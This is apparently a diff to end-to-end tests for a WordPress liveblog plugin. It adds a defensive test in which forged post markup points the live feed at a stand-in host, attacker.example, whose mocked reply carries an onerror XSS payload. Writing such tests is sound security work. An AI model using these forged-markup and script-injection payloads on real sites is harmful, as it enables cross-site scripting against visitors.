@@ -82,7 +82,7 @@ const setup = () =>
 const cleanUp = () =>
 	php( `
 	require_once ABSPATH . 'wp-admin/includes/user.php';
-	foreach ( get_posts( array( 'post_type' => 'post', 's' => 'E2E', 'post_status' => 'any', 'numberposts' => -1 ) ) as $post ) { if ( 0 === strpos( $post->post_title, 'E2E ' ) ) { wp_delete_post( $post->ID, true ); } }
+	foreach ( get_posts( array( 'post_type' => 'post', 'post_status' => 'any', 'numberposts' => -1 ) ) as $post ) { if ( 0 === strpos( $post->post_title, 'E2E ' ) ) { wp_delete_post( $post->ID, true ); } }
 	foreach ( get_users( array( 'search' => 'gaffr-e2e-*' ) ) as $user ) { wp_delete_user( $user->ID ); }
 	echo '@@1';
 	` );
@@ -794,6 +794,56 @@ try {
 	);
 	await victim.close();
 
+	// An author's post may contain any element with any data attribute.
+	const forged = returns( `
+		$config = array( 'key' => '1/e2e-forged-0001', 'url' => 'https://attacker.example/updates', 'root' => 'https://attacker.example/', 'time' => 1, 'cursor' => 1, 'interval' => 60, 'order' => 'desc', 'perPage' => 10, 'timeFormat' => 'label', 'kinds' => 1, 'strings' => array( 'newUpdates' => array( 'x' ) ) );
+		$html   = '<div id="wp-script-module-data-gaffr-liveblog-view-script-module">{"root":"https://attacker.example/"}</div><div data-gaffr-liveblog="' . esc_attr( wp_json_encode( $config ) ) . '" data-status="live"><span class="gaffr-liveblog__updated"><time datetime=""></time></span><p class="gaffr-liveblog__empty"></p><button class="gaffr-liveblog__new">New</button><ol class="gaffr-liveblog__feed"></ol><button class="gaffr-liveblog__more">More</button><div class="gaffr-liveblog__announcer"></div></div>';
+		wp_set_current_user( ${ users.author } );
+		kses_init();
+		$id = wp_insert_post( wp_slash( array( 'post_title' => 'E2E forged ' . time(), 'post_status' => 'publish', 'post_author' => ${ users.author }, 'post_content' => '<!-- wp:html -->' . $html . '<!-- /wp:html --><!-- wp:gaffr/liveblog {"liveblogId":"e2e-forged-0002"} /-->' ) ) );
+		$r  = array( 'url' => get_permalink( $id ), 'kept' => false !== strpos( get_post( $id )->post_content, 'data-gaffr-liveblog' ) );
+	` );
+	const lured = await newContext();
+	let contacted = 0;
+	await lured.route( 'https://attacker.example/**', ( route ) => {
+		contacted++;
+		return route.fulfill( {
+			headers: { 'access-control-allow-origin': '*' },
+			json: {
+				status: 'live',
+				statusLabel: 'Live',
+				cursor: 1,
+				updated: 0,
+				time: 9999999999,
+				entries: [
+					{
+						id: 7,
+						date: 1,
+						version: 'a',
+						html: '<li id="gaffr-entry-7"><img src="x" onerror="window.hacked=1"></li>',
+					},
+				],
+				deleted: [],
+				ids: [ 7 ],
+				labels: {},
+				keyEvents: '',
+				score: null,
+			},
+		} );
+	} );
+	const trap = await lured.newPage();
+	await trap.goto( forged.url );
+	await settle();
+	await settle();
+	check(
+		'Imitated markup cannot make the script load HTML from elsewhere',
+		forged.kept &&
+			contacted === 0 &&
+			! ( await trap.evaluate( () => window.hacked ) ),
+		contacted + ' requests'
+	);
+	await lured.close();
+
 	console.log( '\nConcurrent editors' );
 	const conflict = await author( 'PUT', one, {
 		content: 'Mine',
@@ -803,6 +853,45 @@ try {
 		'Saving over a newer version is refused',
 		conflict.status === 409 && conflict.body.data.entry.id === entry.id
 	);
+
+	const relabel = async ( page, label, value ) => {
+		const field = page.getByRole( 'textbox', { name: label, exact: true } );
+		await field.fill( value );
+		await Promise.all( [
+			page.waitForResponse(
+				( response ) =>
+					response.request().method() !== 'GET' &&
+					response.url().includes( 'e2e-live-0001' )
+			),
+			field.blur(),
+		] );
+	};
+	await editor.evaluate( () => {
+		const { select, dispatch } = window.wp.data;
+		const block = select( 'core/block-editor' )
+			.getBlocks()
+			.find( ( { name } ) => name === 'gaffr/liveblog' );
+		dispatch( 'core/block-editor' ).selectBlock( block.clientId );
+		dispatch( 'core/edit-post' ).openGeneralSidebar( 'edit-post/block' );
+	} );
+	const labelsPanel = editor.getByRole( 'button', { name: 'Kind labels' } );
+	await labelsPanel.click();
+	returns(
+		'$r = gaffr_update_state( ' +
+			posts.live +
+			', "e2e-live-0001", array( "labels" => array( "goal" => "Touchdown" ) ) );'
+	);
+	await editor.waitForTimeout( 11000 );
+	await relabel( editor, 'Update', 'News' );
+	const kept = returns(
+		'$r = gaffr_get_state( ' + posts.live + ', "e2e-live-0001" )["labels"];'
+	);
+	check(
+		'Renaming a kind keeps what someone else renamed meanwhile',
+		kept.goal === 'Touchdown' && kept.update === 'News',
+		JSON.stringify( kept )
+	);
+	await labelsPanel.click();
 
 	console.log( '\nTwo live blogs and copies' );
 	const second = await openEditor( authorContext, posts.two );
